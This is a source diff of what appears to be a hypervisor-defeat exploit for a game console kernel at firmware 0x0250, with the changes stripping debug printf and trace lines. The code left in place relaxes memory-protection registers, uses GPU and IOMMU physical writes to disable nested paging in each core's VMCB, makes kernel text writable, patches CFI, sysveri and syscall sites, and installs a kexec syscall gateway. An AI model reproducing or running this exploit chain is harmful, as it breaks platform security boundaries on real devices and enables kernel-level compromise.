@@ -76,20 +76,17 @@ static int uart_restore_route(struct hv_defeat_ctx *ctx) {
 static int stage0_discover(struct hv_defeat_ctx *ctx) {
   ctx->fw = kernel_get_fw_version() >> 16;
   if (ctx->fw != 0x0250) {
-    printf("  expected fw 0x0250, found 0x%04x\n", ctx->fw);
     return -1;
   }
 
   ctx->kbase = (uint64_t)KERNEL_ADDRESS_DATA_BASE - FW_0250_KDATA_OFFSET;
   if (ctx->kbase != ktext || !INKERNEL(ctx->kbase)) {
-    printf("  inconsistent kernel base 0x%lx\n", ctx->kbase);
     return -1;
   }
 
   int32_t ml4i = (int32_t)kr4_0250(ctx->kbase + FW_0250_DMPML4I);
   int32_t dpi = (int32_t)kr4_0250(ctx->kbase + FW_0250_DMPDPI);
   if (ml4i < 0x100 || ml4i > 0x1FF || dpi < 0 || dpi > 0x1FF) {
-    printf("  invalid DMAP indices ml4i=%d dpi=%d\n", ml4i, dpi);
     return -1;
   }
   ctx->dmap_base =
@@ -101,13 +98,10 @@ static int stage0_discover(struct hv_defeat_ctx *ctx) {
   if (!INKERNEL(ctx->dmap_base) || !INKERNEL(kernel_pml4) || !kernel_cr3 ||
       (kernel_cr3 & 0xFFF) || kernel_cr3 >= 0x1000000000ULL ||
       kernel_pml4 != ctx->dmap_base + kernel_cr3 || ctx->dmap_base != dmap) {
-    printf("  invalid DMAP relation pml4=0x%lx cr3=0x%lx\n", kernel_pml4,
-           kernel_cr3);
     return -1;
   }
 
   if (uart_puts_early(ctx, "[P25:UART]\n")) {
-    printf("  UART transmit probe timed out\n");
     return -1;
   }
 
@@ -127,7 +121,6 @@ static int tmr_relax_for_pa(uint64_t dmap, uint64_t pa, uint32_t *saved,
       continue;
 
     if (*count >= MAX_SAVED_TMRS) {
-      printf("  refusing to modify unsaved tmr[%d]\n", i);
       return -1;
     }
     saved[*count * 2] = (uint32_t)i;
@@ -136,7 +129,6 @@ static int tmr_relax_for_pa(uint64_t dmap, uint64_t pa, uint32_t *saved,
     tmr_write_0250(dmap, TMR_CONFIG(i), TMR_CFG_PERMISSIVE);
     uint32_t v = tmr_read_0250(dmap, TMR_CONFIG(i));
     if (v != TMR_CFG_PERMISSIVE) {
-      printf("  tmr[%d] relax failed: 0x%08x\n", i, v);
       return -1;
     }
   }
@@ -151,7 +143,6 @@ static int stage1_tmr_relax(struct hv_defeat_ctx *ctx) {
   ctx->tmr_disabled = 1;
   uint64_t kpa = (uint64_t)tmr_read_0250(ctx->dmap_base, TMR_BASE(16)) << 16;
   if (!kpa || kpa >= 0x1000000000ULL) {
-    printf("  invalid tmr16 base 0x%lx\n", kpa);
     return -1;
   }
 
@@ -176,7 +167,6 @@ static int stage1_tmr_restore(struct hv_defeat_ctx *ctx) {
     tmr_write_0250(ctx->dmap_base, TMR_CONFIG(index), original);
     uint32_t readback = tmr_read_0250(ctx->dmap_base, TMR_CONFIG(index));
     if (readback != original) {
-      printf("  tmr[%u] restore failed: 0x%08x\n", index, readback);
       failed = 1;
     }
   }
@@ -199,22 +189,18 @@ static int stage2_find_vmcbs(struct hv_defeat_ctx *ctx) {
     if (gpu_0250_read_phys(ptr_pa, &vmcb_va, sizeof(vmcb_va)) ||
         gpu_0250_read_phys(ptr_pa, &vmcb_va_check, sizeof(vmcb_va_check)) ||
         vmcb_va_check != vmcb_va) {
-      printf("  core %2d: unstable VMCB pointer at 0x%lx\n", c, ptr_pa);
       return -2;
     }
     if ((vmcb_va >> 32) != 0xFFFFFFFF || (vmcb_va & 0xFFF)) {
-      printf("  core %2d: invalid VMCB address 0x%lx\n", c, vmcb_va);
       return -2;
     }
     uint64_t vmcb_pa = pmap_kextract_0250(vmcb_va);
 
     if (!vmcb_pa || vmcb_pa >= 0x100000000ULL || (vmcb_pa & 0xFFF)) {
-      printf("  core %2d: bad vmcb_pa 0x%lx\n", c, vmcb_pa);
       return -2;
     }
     for (int i = 0; i < ctx->vmcb_count; i++) {
       if (ctx->vmcb_pas[i] == vmcb_pa) {
-        printf("  core %2d: duplicate vmcb_pa 0x%lx\n", c, vmcb_pa);
         return -2;
       }
     }
@@ -226,21 +212,16 @@ static int stage2_find_vmcbs(struct hv_defeat_ctx *ctx) {
         gpu_0250_read_phys(vmcb_pa + VMCB_N_CR3, &n_cr3, sizeof(n_cr3)) ||
         gpu_0250_read_phys(vmcb_pa + VMCB_N_CR3, &n_cr3_check,
                            sizeof(n_cr3_check))) {
-      printf("  core %2d: VMCB content read failed\n", c);
       return -2;
     }
     if (np != np_check || n_cr3 != n_cr3_check) {
-      printf("  core %2d: unstable VMCB content\n", c);
       return -2;
     }
     if ((np & 0x9) != 0x9 || !n_cr3 || (n_cr3 & 0xFFF) ||
         n_cr3 >= 0x1000000000ULL) {
-      printf("  core %2d: invalid np=0x%lx n_cr3=0x%lx\n", c, np, n_cr3);
       return -2;
     }
     if (ctx->vmcb_count && n_cr3 != ctx->vmcb_n_cr3) {
-      printf("  core %2d: NPT root differs (0x%lx != 0x%lx)\n", c, n_cr3,
-             ctx->vmcb_n_cr3);
       return -2;
     }
 
@@ -258,7 +239,6 @@ static int stage2_find_vmcbs(struct hv_defeat_ctx *ctx) {
 static int iommu_selftest(struct iommu_ctx *iommu, uint64_t dmap,
                           uint64_t scratch_pa) {
   if (!scratch_pa || scratch_pa >= IOMMU_PHYS_ADDR_LIMIT || (scratch_pa & 7)) {
-    printf("  bad scratch PA 0x%lx\n", scratch_pa);
     return -1;
   }
 
@@ -280,7 +260,6 @@ static int iommu_selftest(struct iommu_ctx *iommu, uint64_t dmap,
   if (iommu_0250_write8_pa(iommu, scratch_pa, original) ||
       kernel_copyout(dmap + scratch_pa, &readback, sizeof(readback)) ||
       readback != original) {
-    printf("  scratch restore failed\n");
     return -1;
   }
   return 0;
@@ -293,7 +272,6 @@ static int stage3_patch_vmcbs(struct hv_defeat_ctx *ctx,
 
   int cur = sceKernelGetCurrentCpu();
   if (pin_to_core_0250(cur)) {
-    printf("  failed to pin to current core %d\n", cur);
     return -1;
   }
 
@@ -304,7 +282,6 @@ static int stage3_patch_vmcbs(struct hv_defeat_ctx *ctx,
 
     written = i + 1;
     if (iommu_0250_write8_pa(iommu, pa + VMCB_NP_ENABLE, 0)) {
-      printf("  vmcb[%2d] write failed\n", i);
       failed = 1;
       break;
     }
@@ -312,14 +289,12 @@ static int stage3_patch_vmcbs(struct hv_defeat_ctx *ctx,
     uint64_t readback = ~0ULL;
     if (gpu_0250_read_phys(pa + VMCB_NP_ENABLE, &readback, sizeof(readback)) ||
         readback != 0) {
-      printf("  vmcb[%2d] write verification failed: 0x%lx\n", i, readback);
       failed = 1;
       break;
     }
   }
 
   if (failed || written != ctx->vmcb_count) {
-    printf("  rolling back %d VMCB writes\n", written);
     int rollback_failed = 0;
     for (int i = written - 1; i >= 0; i--) {
       uint64_t pa = ctx->vmcb_pas[i] + VMCB_NP_ENABLE;
@@ -327,7 +302,6 @@ static int stage3_patch_vmcbs(struct hv_defeat_ctx *ctx,
       if (iommu_0250_write8_pa(iommu, pa, ctx->vmcb_np_original[i]) ||
           gpu_0250_read_phys(pa, &readback, sizeof(readback)) ||
           readback != ctx->vmcb_np_original[i]) {
-        printf("  vmcb[%2d] rollback failed\n", i);
         rollback_failed = 1;
       }
     }
@@ -339,7 +313,6 @@ static int stage3_patch_vmcbs(struct hv_defeat_ctx *ctx,
 
   ctx->vmcbs_patched = 1;
   if (unpin_0250()) {
-    printf("  failed to restore broad core affinity\n");
     return -1;
   }
 
@@ -349,7 +322,6 @@ static int stage3_patch_vmcbs(struct hv_defeat_ctx *ctx,
 static int make_entry_rwx(uint64_t entry_va, uint64_t entry, uint64_t target,
                           const char *level) {
   if (entry_va == ~0ULL || !PDE_FIELD(entry, PRESENT)) {
-    printf("  missing %s for 0x%lx\n", level, target);
     return -1;
   }
 
@@ -360,7 +332,6 @@ static int make_entry_rwx(uint64_t entry_va, uint64_t entry, uint64_t target,
   uint64_t readback = 0;
   kernel_copyout(entry_va, &readback, sizeof(readback));
   if (PDE_FIELD(readback, XOTEXT) || !PDE_FIELD(readback, RW)) {
-    printf("  %s verification failed for 0x%lx\n", level, target);
     return -1;
   }
   return 0;
@@ -425,7 +396,6 @@ static int stage_prevalidate_targets(void) {
   uint8_t cfi[sizeof(cfi_expected)] = {0};
   if (read_kernel_phys_0250(ktext + 0x041FCA0, cfi, sizeof(cfi)) ||
       memcmp(cfi, cfi_expected, sizeof(cfi))) {
-    printf("  CFI site is not pristine\n");
     return -1;
   }
 
@@ -433,19 +403,16 @@ static int stage_prevalidate_targets(void) {
   if (read_kernel_phys_0250(ktext + FW_0250_JMP_PTR_RSI, trampoline,
                             sizeof(trampoline)) ||
       trampoline[0] != 0xCC || trampoline[1] != 0xCC) {
-    printf("  trampoline cave is not pristine\n");
     return -1;
   }
 
   uint8_t final_cave[0x200] = {0};
   if (read_kernel_phys_0250(ktext + FW_0250_KERNEL_CODE_CAVE, final_cave,
                             sizeof(final_cave))) {
-    printf("  final entry cave read failed\n");
     return -1;
   }
   for (size_t i = 0; i < sizeof(final_cave); i++) {
     if (final_cave[i] != 0xCC) {
-      printf("  final entry cave is not pristine\n");
       return -1;
     }
   }
@@ -454,14 +421,12 @@ static int stage_prevalidate_targets(void) {
   if (read_kernel_phys_0250(ktext + 0x245BEE0 + 0x70, &jump_entry,
                             sizeof(jump_entry)) ||
       jump_entry != 0xFE684824U) {
-    printf("  hypercall-4 entry is not pristine: 0x%08x\n", jump_entry);
     return -1;
   }
 
   uint8_t sysveri = 0;
   if (read_kernel_phys_0250(ktext + 0x411CD70, &sysveri, sizeof(sysveri)) ||
       sysveri != 1) {
-    printf("  sysveri flag is not pristine: 0x%02x\n", sysveri);
     return -1;
   }
 
@@ -470,7 +435,6 @@ static int stage_prevalidate_targets(void) {
   if (read_kernel_phys_0250(sysent_va, &entry, sizeof(entry)) ||
       entry.n_arg != 0 || entry.sy_call != ktext + 0x026E0D0 ||
       entry.sy_flags != 0 || entry.sy_thrcnt != 4) {
-    printf("  syscall gateway is not pristine\n");
     return -1;
   }
 
@@ -488,7 +452,6 @@ static int stage4_verify(struct hv_defeat_ctx *ctx) {
                              &np, sizeof(np)) &&
              (np & 0x9) == 0;
     if (!ok) {
-      printf("  vmcb[%2d] verification failed: 0x%lx\n", i, np);
       failed = 1;
     }
   }
@@ -499,7 +462,6 @@ static int widen_cpuset_syscall() {
   cpusetid_t new_id;
   int ret = cpuset(&new_id);
   if (ret) {
-    printf("  cpuset() failed: ret=%d errno=%d\n", ret, errno);
     return -1;
   }
   cpuset_t mask;
@@ -509,7 +471,6 @@ static int widen_cpuset_syscall() {
   ret =
       cpuset_setaffinity(CPU_LEVEL_WHICH, CPU_WHICH_CPUSET, new_id, 0x8, &mask);
   if (ret) {
-    printf("  cpuset_setaffinity() failed: ret=%d errno=%d\n", ret, errno);
     return -1;
   }
   return 0;
@@ -537,21 +498,17 @@ static int stage5_patch_kernel(struct hv_defeat_ctx *ctx) {
     uint64_t va = ktext + patch->offset;
     uint64_t pa = pmap_kextract_0250(va);
     if (!pa || pa >= 0x100000000ULL) {
-      printf("  %s bad PA 0x%lx\n", patch->name, pa);
       return -1;
     }
     kernel_copyout(va, current, patch->length);
     if (memcmp(current, patch->original, patch->length) != 0 &&
         memcmp(current, patch->desired, patch->length) != 0) {
-      printf("  %s unexpected bytes %02x %02x\n", patch->name, current[0],
-             current[1]);
       return -1;
     }
     if (memcmp(current, patch->desired, patch->length) != 0)
       kernel_copyin(patch->desired, va, patch->length);
     kernel_copyout(va, current, patch->length);
     if (memcmp(current, patch->desired, patch->length) != 0) {
-      printf("  %s verification failed\n", patch->name);
       return -1;
     }
   }
@@ -564,7 +521,6 @@ static int stage6_install_kexec(void) {
   uint64_t jmp = ktext + FW_0250_JMP_PTR_RSI;
 
   if (!entry_pa || entry_pa >= 0x100000000ULL) {
-    printf("  bad sysent PA\n");
     return -1;
   }
 
@@ -572,7 +528,6 @@ static int stage6_install_kexec(void) {
   kernel_copyout(entry_va, &before, sizeof(before));
   uint64_t original_call = ktext + 0x026E0D0;
   if (before.sy_call != original_call && before.sy_call != jmp) {
-    printf("  unexpected original syscall target\n");
     return -1;
   }
 
@@ -585,8 +540,6 @@ static int stage6_install_kexec(void) {
   kernel_copyout(entry_va, &after, sizeof(after));
   int ok = after.n_arg == 2 && after.sy_call == jmp && after.sy_flags == 0 &&
            after.sy_thrcnt == 1;
-  if (!ok)
-    printf("  syscall gateway verification failed\n");
   return ok ? 0 : -1;
 }
 
@@ -606,14 +559,11 @@ static int reload_vmcbs(void) {
   int failed = 0;
   for (int i = 0; i < 16; i++) {
     if (pin_to_core_0250(i)) {
-      printf("[vmcb-reload] core: %2d affinity failed\n", i);
       failed = 1;
       break;
     }
     int actual_core = sceKernelGetCurrentCpu();
     if (actual_core != i) {
-      printf("[vmcb-reload] requested core %2d, running on %2d\n", i,
-             actual_core);
       failed = 1;
       break;
     }
@@ -634,8 +584,6 @@ static int reload_vmcbs(void) {
 
 __attribute__((noreturn)) static void
 stop_after_committed_failure(struct hv_defeat_ctx *ctx, int error) {
-  printf("HV25 FATAL: failure %d after VMCB commit; cold reboot required\n",
-         error);
   uart_puts_early(ctx, "[P25:FATAL]\n");
   for (;;)
     __asm__ volatile("pause");
@@ -653,7 +601,6 @@ static void configure_gpu_offsets(void) {
   gpu_0250_set_offsets(&offsets);
 }
 
-#define FW250_TRACE(x) do { printf("[FW250-HV] %s\n", x); fflush(stdout); } while(0)
 static int run_hv_flow(void) {
   struct hv_defeat_ctx ctx;
   struct iommu_ctx iommu;
@@ -665,7 +612,6 @@ static int run_hv_flow(void) {
   int loader_ready = 0;
   int committed = 0;
 
-  FW250_TRACE("01 discover kernel");
   if ((r = stage0_discover(&ctx)))
     goto out;
 
@@ -681,11 +627,9 @@ static int run_hv_flow(void) {
   if ((r = gpu_0250_init()))
     goto out;
 
-  FW250_TRACE("02 relax memory protection");
   if ((r = stage1_tmr_relax(&ctx)))
     goto out;
 
-  FW250_TRACE("03 initialize IOMMU");
   if ((r = iommu_0250_init(&iommu, ctx.kbase)))
     goto out;
 
@@ -693,7 +637,6 @@ static int run_hv_flow(void) {
                           gpu_0250_get_ctx()->transfer_real_pa + 0x100000)))
     goto out;
 
-  FW250_TRACE("04 discover VMCBs");
   if ((r = stage2_find_vmcbs(&ctx)))
     goto out;
 
@@ -703,7 +646,6 @@ static int run_hv_flow(void) {
   if ((r = uart_puts_early(&ctx, "[P25:COMMIT]\n")))
     goto out;
 
-  FW250_TRACE("05 commit VMCBs");
   if ((r = stage3_patch_vmcbs(&ctx, &iommu))) {
     if (ctx.vmcbs_patched)
       committed = 1;
@@ -711,11 +653,9 @@ static int run_hv_flow(void) {
   }
   committed = 1;
 
-  FW250_TRACE("06 reload VMCBs");
   if ((r = reload_vmcbs()))
     goto out;
 
-  FW250_TRACE("07 update kernel text rights");
   if ((r = stage3b_remove_xotext(&ctx)))
     goto out;
 
@@ -725,26 +665,19 @@ static int run_hv_flow(void) {
   if ((r = stage4_verify(&ctx)))
     goto out;
 
-  FW250_TRACE("08 patch kernel gateways");
   if ((r = stage5_patch_kernel(&ctx)))
     goto out;
 
-  FW250_TRACE("09 install syscall gateway");
   if ((r = stage6_install_kexec()))
     goto out;
 
-  printf("[FW250-HV] 09a install Linux wake entry before TMR restore\n");
-  fflush(stdout);
   r = fw250_early_resume_install();
-  printf("[FW250-HV] 09b wake-entry install result=%d\n", r);
-  fflush(stdout);
   if (r)
     goto out;
 
   if ((r = stage1_tmr_restore(&ctx)))
     goto out;
 
-  FW250_TRACE("10 hypervisor prep complete");
   loader_ready = 1;
 
 out:
@@ -764,8 +697,8 @@ out:
     r = -30;
   if (committed && r)
     stop_after_committed_failure(&ctx, r);
-  if (r && uart_restore_route(&ctx))
-    printf("  UART route restore failed\n");
+  if (r)
+    uart_restore_route(&ctx);
   if (!r && loader_ready)
     uart_puts_early(&ctx, "[P25:READY]\n");
   return r;
